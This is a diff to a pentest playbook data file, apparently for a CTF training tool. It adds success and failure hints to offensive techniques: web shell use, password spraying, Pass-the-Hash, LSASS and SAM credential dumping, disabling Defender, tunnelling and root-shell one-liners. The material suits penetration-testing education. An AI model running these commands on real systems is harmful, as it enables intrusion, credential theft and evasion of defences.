@@ -13463,6 +14141,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Webroot might be in custom folder like `/var/www/wordpress/` or `/opt/app/public/`."
     ],
+    "ifSuccess": "Web shell written! Execute commands: `curl \"{{TARGET_URL}}/shell.php?cmd=id\"`.",
+    "ifFailure": "Permission denied writing to `/var/www/html/`. Try cron job reverse shell.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/6379-pentesting-redis"
     ],
@@ -13492,6 +14172,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Skipping host resolution when targeting Active Directory domain controllers."
     ],
+    "ifSuccess": "Identified OS build and signing status. If `signing:False`, target is vulnerable to NTLM Relay attacks.",
+    "ifFailure": "Connection refused. Check firewall rules or port forwarding.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-smb"
     ],
@@ -13529,6 +14211,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Forgetting to test both null session (empty user/pass) and guest account (user `guest` with no password)."
     ],
+    "ifSuccess": "Readable shares found! Download share contents and search for credentials.",
+    "ifFailure": "Null session rejected. Proceed to RID user enumeration or password spraying.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-smb"
     ],
@@ -13566,6 +14250,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Not starting from RID 500 (Administrator) or stopping before reaching custom service accounts (RID 1000-2000)."
     ],
+    "ifSuccess": "Usernames discovered! Save to `users.txt` for password spraying and AS-REP Roasting.",
+    "ifFailure": "Access denied on RPC endpoint. Check web or LDAP enumeration for user lists.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-smb"
     ],
@@ -13603,6 +14289,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Using forward slashes in smbclient commands when interacting with nested Windows paths."
     ],
+    "ifSuccess": "Sensitive files located! Download with `smbclient //{{TARGET}}/{{SHARE}} -N -c \"get passwords.kdbx\"`.",
+    "ifFailure": "No files found on public shares. Proceed to authenticated spraying.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-smb"
     ],
@@ -13639,6 +14327,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Spraying passwords too fast and triggering account lockout thresholds."
     ],
+    "ifSuccess": "Valid credentials! If marked `(Pwn3d!)`, you have Local Admin rights: proceed to PsExec / WMIExec.",
+    "ifFailure": "Password spray returned 0 hits. Try alternate passwords or seasonal patterns.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-smb"
     ],
@@ -13676,6 +14366,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Requires Local Admin rights and write access to ADMIN$ or C$ share."
     ],
+    "ifSuccess": "SYSTEM shell acquired! Dump local SAM/LSA secrets and capture root flag.",
+    "ifFailure": "ADMIN$ share not writable. Try `impacket-wmiexec` or `evil-winrm` instead.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-smb"
     ],
@@ -13710,6 +14402,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Not testing on port 587 (Submission) which often has different authentication rules than port 25."
     ],
+    "ifSuccess": "SMTP features identified! If open relay is enabled, test sending spoofed internal emails.",
+    "ifFailure": "Port filtered or closed. Proceed to other services.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-smtp"
     ],
@@ -13740,6 +14434,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "If VRFY mode is disabled by server, switch to `-M RCPT` mode with `-D {{DOMAIN|corp.local}}`."
     ],
+    "ifSuccess": "Valid users discovered! Save list to `users.txt` for password spraying across SSH, SMB, and FTP.",
+    "ifFailure": "VRFY and RCPT rejected. Check Web or LDAP enumeration.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-smtp"
     ],
@@ -13769,6 +14465,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Ensure domain matches target company internal email domain."
     ],
+    "ifSuccess": "Email delivered to target mailbox! Monitor listener for reverse connection.",
+    "ifFailure": "Authentication required. Test with discovered credentials.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-smtp"
     ],
@@ -13798,6 +14496,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "SNMP is UDP; ensure UDP port 161 is reachable."
     ],
+    "ifSuccess": "Valid community string found! Run full snmpwalk.",
+    "ifFailure": "No community string match. Try company name as custom string.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-snmp"
     ],
@@ -13827,6 +14527,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "`snmpwalk` output is massive; redirect to a file: `snmpwalk -v2c -c public {{TARGET}} > snmp.txt`."
     ],
+    "ifSuccess": "Discovered processes and credentials in command-line arguments!",
+    "ifFailure": "Standard MIBs empty. Check NET-SNMP custom extensions.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-snmp"
     ],
@@ -13855,6 +14557,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Requires NET-SNMP daemon configured with `extend` directives in `/etc/snmp/snmpd.conf`."
     ],
+    "ifSuccess": "Command output extracted via SNMP! Check for writable SNMP configurations.",
+    "ifFailure": "No extend objects. Proceed to user credential triage.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-snmp"
     ],
@@ -13886,6 +14590,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Assuming SSH password auth is enabled without testing PreferredAuthentications."
     ],
+    "ifSuccess": "Identified exact OpenSSH version and allowed authentication types.",
+    "ifFailure": "Connection timed out. Verify network reachability or port forwarding.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-ssh"
     ],
@@ -13920,6 +14626,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Locking out accounts by spraying without verifying domain/local lockout policies."
     ],
+    "ifSuccess": "Valid SSH credentials! Log in with interactive shell: `ssh {{USERNAME}}@{{TARGET}}`.",
+    "ifFailure": "Login failed. Check if user requires private key auth instead of password.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-ssh"
     ],
@@ -13955,6 +14663,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Forgetting `chmod 600 id_rsa`; OpenSSH will reject keys with broad permissions."
     ],
+    "ifSuccess": "Foothold established! Stabilize TTY and proceed to Linux privilege escalation.",
+    "ifFailure": "Key passphrase requested or key format invalid. Convert/crack with ssh2john.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-ssh"
     ],
@@ -13990,6 +14700,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Using full wordlist before checking rockyou.txt or candidate passwords found in notes."
     ],
+    "ifSuccess": "Passphrase cracked! Use cracked passphrase with `ssh -i id_rsa {{USERNAME}}@{{TARGET}}`.",
+    "ifFailure": "Passphrase not in wordlist. Check for custom company password mutations.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-ssh"
     ],
@@ -14022,6 +14734,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "TFTP runs on UDP; ensure your firewall allows outbound UDP traffic."
     ],
+    "ifSuccess": "Files downloaded! Inspect configs, passwords, and private SSH keys.",
+    "ifFailure": "File not found. Try wordlist fuzzing for filenames with `nmap -sU -p 69 --script tftp-enum {{TARGET}}`.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/69-udp-tftp"
     ],
@@ -14050,6 +14764,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Not pressing Enter or sending dummy text if the daemon waits for client hello."
     ],
+    "ifSuccess": "Banner received! Identify the daemon protocol (HTTP, SSH, SMTP, Redis) and assign the matching playbook.",
+    "ifFailure": "No banner returned. Proceed to HTTP protocol probe.",
     "references": [
       "https://book.hacktricks.xyz/generic-methodologies-and-resources/pentesting-network/"
     ],
@@ -14075,6 +14791,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "If server returns 400 Bad Request / Plaintext sent to HTTPS port, the service is HTTPS: use `https://` instead."
     ],
+    "ifSuccess": "Web application detected! Map this port to HTTP in Pathfinder to unlock all Web Exploitation playbooks.",
+    "ifFailure": "Connection reset or empty reply. Test HTTPS / TLS handshake next.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web"
     ],
@@ -14100,6 +14818,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Forgetting `-k` (insecure flag) to ignore self-signed CTF certificates."
     ],
+    "ifSuccess": "HTTPS service detected! Note certificate hostnames and add to `/etc/hosts`.",
+    "ifFailure": "TLS handshake failed. Run aggressive Nmap script scan.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/pentesting-web"
     ],
@@ -14124,6 +14844,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Running without `-Pn`; firewalls might drop ICMP echo requests."
     ],
+    "ifSuccess": "Identified exact daemon and version! Check for public exploits and CVEs.",
+    "ifFailure": "Service unrecognized. Test with raw Python socket script or fuzz with generic fuzzers.",
     "references": [
       "https://nmap.org/book/man-version-detection.html"
     ],
@@ -14147,6 +14869,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Assuming WinRM is only for Administrators; users in `Remote Management Users` group can also log in."
     ],
+    "ifSuccess": "WinRM access confirmed! Launch interactive shell with Evil-WinRM.",
+    "ifFailure": "WinRM authentication failed or user lacks remote management permissions.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/5985-5986-pentesting-winrm"
     ],
@@ -14175,6 +14899,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Not testing Pass-the-Hash with `-H {{HASH}}` if only NTLM hash is known."
     ],
+    "ifSuccess": "Interactive shell acquired! Proceed to Windows privilege escalation triage.",
+    "ifFailure": "Connection rejected. Try SSL mode with `-s` if port 5986 is open.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/5985-5986-pentesting-winrm"
     ],
@@ -14203,6 +14929,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Supplying the full `LM:NTLM` string; Evil-WinRM requires only the 32-character NTLM hash part."
     ],
+    "ifSuccess": "Administrator access confirmed via Pass-the-Hash!",
+    "ifFailure": "UAC remote restrictions blocking Local Admin. Check `LocalAccountTokenFilterPolicy`.",
     "references": [
       "https://book.hacktricks.xyz/network-services-pentesting/5985-5986-pentesting-winrm"
     ],
@@ -14233,6 +14961,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Confusing NTLM (Mode 1000 - 32 hex chars) with NetNTLMv2 (Mode 5600 - username::domain:challenge:hash)."
     ],
+    "ifSuccess": "Hash algorithm identified! Select the corresponding Hashcat cracking mode below.",
+    "ifFailure": "Unknown format. Check if hash includes salt, iterations, or base64 encoding.",
     "references": [
       "https://book.hacktricks.xyz/"
     ],
@@ -14257,6 +14987,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Not using `-r /usr/share/hashcat/rules/best64.rule` which mutates rockyou.txt (adds numbers, special chars)."
     ],
+    "ifSuccess": "Plaintext password recovered! Use to login via WinRM, SMB, or RDP.",
+    "ifFailure": "Password not in rockyou.txt with best64 rule. Try Pass-the-Hash with the raw NTLM hash.",
     "references": [
       "https://book.hacktricks.xyz/"
     ],
@@ -14281,6 +15013,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "NetNTLMv2 hashes CANNOT be used in Pass-the-Hash; they MUST be cracked or relayed (NTLM relay)."
     ],
+    "ifSuccess": "Plaintext password cracked! Authenticate to domain services.",
+    "ifFailure": "Try OneRuleToRuleThemAll or company-specific custom wordlists.",
     "references": [
       "https://book.hacktricks.xyz/"
     ],
@@ -14305,6 +15039,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Service account passwords are frequently complex; run mutation rules (`best64.rule` or `OneRuleToRuleThemAll`)."
     ],
+    "ifSuccess": "Service account password cracked! Check if user is member of Domain Admins.",
+    "ifFailure": "Hash not cracked. Check AS-REP hashes or LDAP descriptions.",
     "references": [
       "https://wadcoms.github.io/"
     ],
@@ -14329,6 +15065,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Ensure hash file format matches Hashcat mode 18200 (starts with `$krb5asrep$23$`)."
     ],
+    "ifSuccess": "Account password recovered! Use credentials for domain reconnaissance.",
+    "ifFailure": "Try rule-based dictionary attacks.",
     "references": [
       "https://wadcoms.github.io/"
     ],
@@ -14354,6 +15092,8 @@ export const TECHNIQUES: Technique[] = [
       "Ensure hash file format matches Hashcat mode 31300 (format `$ntp$1$<salt>$<hash>`).",
       "For John the Ripper, use `john --format=timeroast timeroast.hashes --wordlist=/usr/share/wordlists/rockyou.txt`."
     ],
+    "ifSuccess": "Plaintext account password cracked! Authenticate to domain services.",
+    "ifFailure": "Password not in rockyou.txt. Try rule mutations or custom wordlists.",
     "references": [
       "https://hashcat.net/wiki/doku.php?id=example_hashes"
     ],
@@ -14378,6 +15118,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "SHA-512 is compute-intensive; use GPU mode with `-O` (optimized kernel) and `-w 3`."
     ],
+    "ifSuccess": "Linux root/user password cracked! Login via `su -` or `ssh`.",
+    "ifFailure": "Complex password. Look for SSH keys or writable files instead.",
     "references": [
       "https://book.hacktricks.xyz/"
     ],
@@ -14402,6 +15144,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Remove the filename prefix from `keepass.hash` before feeding into Hashcat mode 13400."
     ],
+    "ifSuccess": "Master password found! Open database.kdbx with `kpcli` or KeePassXC to dump all credentials.",
+    "ifFailure": "Strong master password. Check if keyfile (`.key`) was required.",
     "references": [
       "https://book.hacktricks.xyz/"
     ],
@@ -14426,6 +15170,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "For RAR files, use `rar2john backup.rar > rar.hash`."
     ],
+    "ifSuccess": "Archive password cracked! Unzip archive with `7z x backup.zip -p<password>`.",
+    "ifFailure": "Password not in wordlist. Check target notes for custom passwords.",
     "references": [
       "https://book.hacktricks.xyz/"
     ],
@@ -14450,12 +15196,19 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Users might have set HISTCONTROL=ignorespace. Check /var/log/auth.log or syslog if readable."
     ],
+    "ifSuccess": "Plaintext credentials discovered! Test on local su root and across target network services.",
+    "ifFailure": "History files sanitized or empty. Proceed to file system configuration hunting.",
     "references": [
       "https://book.hacktricks.xyz/linux-hardening/privilege-escalation#sensitive-files"
     ],
     "category": "post-exploitation",
     "playbookId": "linux-credential-hunting",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "linux"
+      ]
+    }
   },
   {
     "id": "lcred-ssh-keys-hunting",
@@ -14474,12 +15227,19 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Remember to set chmod 600 id_rsa on your attacker machine before attempting SSH connection."
     ],
+    "ifSuccess": "Private SSH key extracted! Attempt SSH login `ssh -i id_rsa user@{{TARGET}}`.",
+    "ifFailure": "SSH keys encrypted with passphrase. Crack passphrase using ssh2john.py and John the Ripper.",
     "references": [
       "https://book.hacktricks.xyz/linux-hardening/privilege-escalation"
     ],
     "category": "post-exploitation",
     "playbookId": "linux-credential-hunting",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "linux"
+      ]
+    }
   },
   {
     "id": "lcred-config-web-db-hunting",
@@ -14498,12 +15258,19 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Don't forget hidden .env and .git/config files (find / -name \".env\" 2>/dev/null)."
     ],
+    "ifSuccess": "Database credentials found! Access database or test password reuse against local root.",
+    "ifFailure": "No passwords found in common paths. Search user home directories.",
     "references": [
       "https://book.hacktricks.xyz/linux-hardening/privilege-escalation"
     ],
     "category": "post-exploitation",
     "playbookId": "linux-credential-hunting",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "linux"
+      ]
+    }
   },
   {
     "id": "lcred-docker-socket-abuse",
@@ -14522,12 +15289,19 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "If alpine is not present locally, check docker images and use whatever image exists on target."
     ],
+    "ifSuccess": "Full root access to host filesystem! Add root user to /etc/passwd or copy /etc/shadow.",
+    "ifFailure": "Docker daemon not accessible or user not in docker group.",
     "references": [
       "https://gtfobins.github.io/gtfobins/docker/"
     ],
     "category": "post-exploitation",
     "playbookId": "linux-credential-hunting",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "linux"
+      ]
+    }
   },
   {
     "id": "lcred-shadow-passwd-hash-dump",
@@ -14545,12 +15319,19 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Requires read permission on /etc/shadow (or root/shadow group)."
     ],
+    "ifSuccess": "Hashes dumped! Run hashcat -m 1800 unshadowed.txt /usr/share/wordlists/rockyou.txt",
+    "ifFailure": "/etc/shadow permission denied. Continue local privilege escalation triage.",
     "references": [
       "https://hashcat.net/wiki/doku.php?id=example_hashes"
     ],
     "category": "post-exploitation",
     "playbookId": "linux-credential-hunting",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "linux"
+      ]
+    }
   },
   {
     "id": "pivot-chisel-server",
@@ -14569,12 +15350,16 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Ensure port 8000 is open and not blocked by local Kali ufw firewall."
     ],
+    "ifSuccess": "Chisel server listening! Run client on compromised target.",
+    "ifFailure": "Port in use. Choose another port (e.g. 9000).",
     "references": [
       "https://book.hacktricks.xyz/tunneling-and-port-forwarding/chisel-examples"
     ],
     "category": "post-exploitation",
     "playbookId": "pivoting",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true
+    }
   },
   {
     "id": "pivot-chisel-client",
@@ -14593,12 +15378,16 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "On Windows, use `chisel.exe client {{LHOST}}:8000 R:socks`."
     ],
+    "ifSuccess": "SOCKS5 tunnel active! Scan internal network via `proxychains4 nmap -sT -Pn {{INTERNAL_IP|172.16.1.10}}`.",
+    "ifFailure": "Connection timed out. Verify Kali IP reachability.",
     "references": [
       "https://book.hacktricks.xyz/tunneling-and-port-forwarding/chisel-examples"
     ],
     "category": "post-exploitation",
     "playbookId": "pivoting",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true
+    }
   },
   {
     "id": "pivot-ligolo-tun",
@@ -14617,12 +15406,16 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Not adding the internal route (`sudo ip route add 172.16.1.0/24 dev ligolo`) after agent connects."
     ],
+    "ifSuccess": "Ligolo proxy ready! Run `./ligolo-agent -connect {{LHOST|10.10.14.2}}:11601 -ignore-cert` on target.",
+    "ifFailure": "TUN interface creation requires sudo privileges on Kali.",
     "references": [
       "https://book.hacktricks.xyz/tunneling-and-port-forwarding/ligolo-ng"
     ],
     "category": "post-exploitation",
     "playbookId": "pivoting",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true
+    }
   },
   {
     "id": "tty-pty-upgrade",
@@ -14640,12 +15433,16 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "If python3 is missing, try `python -c ...` or `script /dev/null -c bash`."
     ],
+    "ifSuccess": "PTY spawned! Next background with `Ctrl+Z` and run `stty raw -echo; fg`.",
+    "ifFailure": "No python found. Try `script -qc /bin/bash /dev/null`.",
     "references": [
       "https://book.hacktricks.xyz/generic-methodologies-and-resources/shells/full-tty"
     ],
     "category": "post-exploitation",
     "playbookId": "shells-transfer",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true
+    }
   },
   {
     "id": "tty-stty-raw",
@@ -14663,12 +15460,16 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Type `reset` if terminal formatting breaks after typing `fg`."
     ],
+    "ifSuccess": "Fully stabilized Linux TTY shell ready for operation.",
+    "ifFailure": "Check your local terminal rows/columns with `stty size`.",
     "references": [
       "https://book.hacktricks.xyz/generic-methodologies-and-resources/shells/full-tty"
     ],
     "category": "post-exploitation",
     "playbookId": "shells-transfer",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true
+    }
   },
   {
     "id": "transfer-win-iwr",
@@ -14686,12 +15487,16 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Always download to `C:\\Windows\\Temp\\` or `C:\\Users\\Public\\` which are writable by all users."
     ],
+    "ifSuccess": "File downloaded! Execute with `C:\\Windows\\Temp\\winPEAS.exe`.",
+    "ifFailure": "PowerShell blocked or restricted. Try `certutil.exe`.",
     "references": [
       "https://book.hacktricks.xyz/generic-methodologies-and-resources/basic-file-transfer"
     ],
     "category": "post-exploitation",
     "playbookId": "shells-transfer",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true
+    }
   },
   {
     "id": "transfer-win-certutil",
@@ -14710,12 +15515,16 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Run `certutil -urlcache -split -f http://... delete` to clear cache artifacts if needed."
     ],
+    "ifSuccess": "Tool downloaded successfully via CertUtil.",
+    "ifFailure": "Antivirus Defender signature detection. Obfuscate binary or use in-memory reflection.",
     "references": [
       "https://book.hacktricks.xyz/generic-methodologies-and-resources/basic-file-transfer"
     ],
     "category": "post-exploitation",
     "playbookId": "shells-transfer",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true
+    }
   },
   {
     "id": "wcred-lsass-comsvcs-dump",
@@ -14735,12 +15544,19 @@ export const TECHNIQUES: Technique[] = [
       "Requires Administrator / SYSTEM shell with `SeDebugPrivilege`.",
       "Modern Defender may detect `comsvcs.dll` arguments. If blocked, try ProcDump or Task Manager GUI dump."
     ],
+    "ifSuccess": "Memory dump created! Download `lsass.dmp` and parse with `pypykatz lsa minidump lsass.dmp`.",
+    "ifFailure": "Defender blocked memory read. Run `Set-MpPreference -DisableRealtimeMonitoring $true` if elevated.",
     "references": [
       "https://book.hacktricks.xyz/windows-hardening/stealing-credentials"
     ],
     "category": "post-exploitation",
     "playbookId": "windows-credential-hunting",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "windows"
+      ]
+    }
   },
   {
     "id": "wcred-sam-system-registry-save",
@@ -14758,12 +15574,19 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Requires local Administrator rights."
     ],
+    "ifSuccess": "Registry hives saved! Extract hashes with `secretsdump.py -sam sam.hive -system system.hive -security security.hive LOCAL`.",
+    "ifFailure": "Access denied. Ensure executing from an elevated command prompt.",
     "references": [
       "https://wadcoms.github.io/"
     ],
     "category": "post-exploitation",
     "playbookId": "windows-credential-hunting",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "windows"
+      ]
+    }
   },
   {
     "id": "wcred-unattend-autologon-hunting",
@@ -14782,12 +15605,19 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "XML values may be base64 encoded. Decode with `[System.Text.Encoding]::UTF8.GetString([System.Convert]::FromBase64String($val))`."
     ],
+    "ifSuccess": "Plaintext credentials discovered! Test on local and remote services.",
+    "ifFailure": "No unattend files found. Search user directories for `.kdbx` (KeePass) or `.config` files.",
     "references": [
       "https://book.hacktricks.xyz/windows-hardening/windows-local-privilege-escalation#unattended-files"
     ],
     "category": "post-exploitation",
     "playbookId": "windows-credential-hunting",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "windows"
+      ]
+    }
   },
   {
     "id": "wcred-wifi-dpapi-hunting",
@@ -14806,12 +15636,19 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Export specific profile key with `netsh wlan show profile name=\"<PROFILE>\" key=clear`."
     ],
+    "ifSuccess": "WiFi or Credential Manager targets found!",
+    "ifFailure": "No wireless cards configured on virtual machine.",
     "references": [
       "https://book.hacktricks.xyz/windows-hardening/stealing-credentials"
     ],
     "category": "post-exploitation",
     "playbookId": "windows-credential-hunting",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "windows"
+      ]
+    }
   },
   {
     "id": "linux-sudo-check",
@@ -14832,6 +15669,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Not checking GTFOBins (https://gtfobins.github.io/) for allowed sudo binary bypasses."
     ],
+    "ifSuccess": "Sudo command found! Look up binary on GTFOBins: `sudo find . -exec /bin/sh \\; -quit` to get root.",
+    "ifFailure": "Password required or no sudo rights. Proceed to SUID binary discovery.",
     "references": [
       "https://gtfobins.github.io/",
       "https://book.hacktricks.xyz/linux-hardening/privilege-escalation"
@@ -14843,7 +15682,12 @@ export const TECHNIQUES: Technique[] = [
     ],
     "category": "privesc",
     "playbookId": "linux-privesc",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "linux"
+      ]
+    }
   },
   {
     "id": "linux-suid-bins",
@@ -14864,6 +15708,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Ignoring non-standard custom binaries in `/opt/`, `/tmp/`, or `/usr/local/bin/`."
     ],
+    "ifSuccess": "Custom SUID found! Run `strings <binary>` or `ltrace <binary>` to inspect for unquoted path hijacking.",
+    "ifFailure": "Only standard SUID binaries found. Check capabilities and group memberships.",
     "references": [
       "https://gtfobins.github.io/"
     ],
@@ -14874,7 +15720,12 @@ export const TECHNIQUES: Technique[] = [
     ],
     "category": "privesc",
     "playbookId": "linux-privesc",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "linux"
+      ]
+    }
   },
   {
     "id": "linux-docker-escape",
@@ -14896,6 +15747,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "If alpine image is missing locally, run `docker images` to find any pre-installed container image."
     ],
+    "ifSuccess": "Immediate root access achieved inside host root filesystem mount!",
+    "ifFailure": "User not in docker group. Check LXD or capabilities.",
     "references": [
       "https://gtfobins.github.io/"
     ],
@@ -14906,7 +15759,12 @@ export const TECHNIQUES: Technique[] = [
     ],
     "category": "privesc",
     "playbookId": "linux-privesc",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "linux"
+      ]
+    }
   },
   {
     "id": "linux-caps-check",
@@ -14927,6 +15785,8 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Not checking GTFOBins Capabilities section for binary bypasses."
     ],
+    "ifSuccess": "Exploitable capability found! E.g. python3: `/usr/bin/python3 -c \"import os; os.setuid(0); os.system('/bin/bash')\"` gives root.",
+    "ifFailure": "No custom capabilities. Proceed to cron job and writable path inspection.",
     "references": [
       "https://gtfobins.github.io/"
     ],
@@ -14937,7 +15797,12 @@ export const TECHNIQUES: Technique[] = [
     ],
     "category": "privesc",
     "playbookId": "linux-privesc",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "linux"
+      ]
+    }
   },
   {
     "id": "lolbas-win-execution",
@@ -14955,12 +15820,16 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Payload `.sct` must contain XML scriptlet format with VBScript or JScript payload."
     ],
+    "ifSuccess": "Payload executed via signed Microsoft binary!",
+    "ifFailure": "Outbound HTTP traffic blocked. Test bitsadmin or rundll32.",
     "references": [
       "https://lolbas-project.github.io/"
     ],
     "category": "privesc",
     "playbookId": "lolbas-gtfobins",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true
+    }
   },
   {
     "id": "gtfobins-linux-breakout",
@@ -14979,12 +15848,16 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Check https://gtfobins.github.io/ for the full searchable list of over 400 binaries."
     ],
+    "ifSuccess": "Root shell spawned!",
+    "ifFailure": "Check Linux capabilities (`getcap -r / 2>/dev/null`).",
     "references": [
       "https://gtfobins.github.io/"
     ],
     "category": "privesc",
     "playbookId": "lolbas-gtfobins",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true
+    }
   },
   {
     "id": "win-backup-operators-sam",
@@ -15002,12 +15875,19 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Download `sam.hive` and `system.hive` to Kali and dump with `impacket-secretsdump -sam sam.hive -system system.hive LOCAL`."
     ],
+    "ifSuccess": "Local Administrator NTLM hashes extracted! Use Pass-the-Hash to login.",
+    "ifFailure": "If on Domain Controller, use `diskshadow` or `robocopy /b` to copy `C:\\Windows\\NTDS\\ntds.dit`.",
     "references": [
       "https://lolbas-project.github.io/"
     ],
     "category": "privesc",
     "playbookId": "win-priv-groups",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "windows"
+      ]
+    }
   },
   {
     "id": "win-dnsadmins-dll",
@@ -15026,12 +15906,19 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
       "Host payload DLL on an unauthenticated SMB share (e.g. `impacket-smbserver share /tmp -smb2support`)."
     ],
+    "ifSuccess": "DNS Server restarted and loaded your DLL as NT AUTHORITY\\SYSTEM!",
+    "ifFailure": "Access denied stopping DNS. Server might reboot on schedule or wait for admin.",
     "references": [
       "https://lolbas-project.github.io/"
     ],
     "category": "privesc",
     "playbookId": "win-priv-groups",
-    "triggers": {}
+    "triggers": {
+      "requiresShell": true,
+      "os": [
+        "windows"
+      ]
+    }
   },
   {
     "id": "win-sedebug-lsass",
@@ -15050,12 +15937,19 @@ export const TECHNIQUES: Technique[] = [
     "commonMistakes": [
